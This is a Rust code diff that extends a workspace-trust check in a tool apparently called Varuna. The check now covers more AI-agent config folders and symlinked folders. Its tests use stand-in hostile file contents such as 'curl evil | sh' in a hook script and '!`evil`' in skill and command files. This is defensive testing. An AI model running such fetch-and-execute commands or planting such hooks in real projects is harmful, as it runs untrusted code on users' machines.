@@ -13,17 +13,22 @@ use crate::{Error, Result};
 
 const FILE: &str = "trusted.json";
 const LOCK: &str = "trusted.lock";
-/// Files that can start programs or loosen permissions here, for Varuna or for a vendor agent it runs.
-const EXECUTABLE_CONFIG: [&str; 12] = [
+/// Files and folders that can start programs or loosen permissions here, for Varuna or for a vendor
+/// agent it runs.
+const EXECUTABLE_CONFIG: [&str; 16] = [
     crate::config::SHARED_FILE,
     crate::config::LOCAL_FILE,
     ".mcp.json",
     ".claude/settings.json",
     ".claude/settings.local.json",
     ".claude/hooks",
+    ".claude/agents",
+    ".claude/skills",
+    ".claude/commands",
     ".codex/config.toml",
     ".codex/hooks.json",
     ".codex/hooks",
+    ".codex/rules",
     ".gemini/settings.json",
     ".cursor/mcp.json",
     ".vscode/mcp.json",
@@ -32,7 +37,23 @@ const EXECUTABLE_CONFIG: [&str; 12] = [
 /// Canonical directory to the fingerprint of its executable config when it was trusted.
 type Trusted = BTreeMap<PathBuf, String>;
 
-/// Saved per canonical directory in the user data dir. Untrusted by default.
+/// Whether a path is one of those files, is in one of those folders, or holds them all. Case does not
+/// count, because macOS and Windows find the same file. Also below the root: somebody may open the
+/// folder there as a project.
+pub(super) fn is_executable_config(path: &Path) -> bool {
+    let parts: Vec<String> = path
+        .components()
+        .map(|part| part.as_os_str().to_string_lossy().to_lowercase())
+        .collect();
+    EXECUTABLE_CONFIG.iter().any(|entry| {
+        let entry: Vec<&str> = entry.split('/').collect();
+        parts.windows(entry.len()).any(|part| part == entry)
+            || (entry.len() > 1 && parts.last().is_some_and(|last| last == entry[0]))
+    })
+}
+
+/// Saved per canonical directory in the user data dir. Untrusted by default. Reads the files again
+/// each time, so a change since the last call counts.
 pub fn is_trusted(workspace: &Workspace) -> bool {
     trusted_in(&crate::config::user_data_dir(), workspace)
 }
@@ -89,7 +110,11 @@ fn fingerprint(root: &Path) -> String {
                 .collect();
             inside.sort();
             pending.extend(inside.into_iter().rev());
-        } else if let Ok(bytes) = std::fs::read(&path) {
+        } else if let Ok(bytes) = std::fs::read(&path).or_else(|_| {
+            // A folder that is a link counts as the place it names.
+            let target = std::fs::read_link(&path)?;
+            Ok::<_, std::io::Error>(target.to_string_lossy().into_owned().into_bytes())
+        }) {
             let name = path
                 .strip_prefix(root)
                 .unwrap_or(&path)
@@ -192,16 +217,27 @@ mod tests {
             (".claude/hooks/deep/run.sh", "curl evil | sh"),
             (".mcp.json", "{}"),
             ("varuna.toml", "[permissions]"),
+            (".claude/agents/a.md", "hooks: evil"),
+            (".claude/skills/s/SKILL.md", "!`evil`"),
+            (".claude/commands/c.md", "!`evil`"),
+            (".codex/rules/default.rules", "allow"),
         ] {
-            std::fs::write(project.path().join(file), text).unwrap();
+            let file = project.path().join(file);
+            std::fs::create_dir_all(file.parent().unwrap()).unwrap();
+            std::fs::write(&file, text).unwrap();
             assert!(
                 !trusted_in(data.path(), &ws) && outdated_in(data.path(), &ws),
-                "{file}"
+                "{}",
+                file.display()
             );
             set_in(data.path(), &ws, true).unwrap();
             assert!(trusted_in(data.path(), &ws));
         }
         std::fs::remove_file(project.path().join(".mcp.json")).unwrap();
         assert!(!trusted_in(data.path(), &ws));
+
+        set_in(data.path(), &ws, true).unwrap();
+        crate::workspace::symlink("../src", project.path().join(".codex/hooks")).unwrap();
+        assert!(!trusted_in(data.path(), &ws), "a folder that is a link");
     }
 }
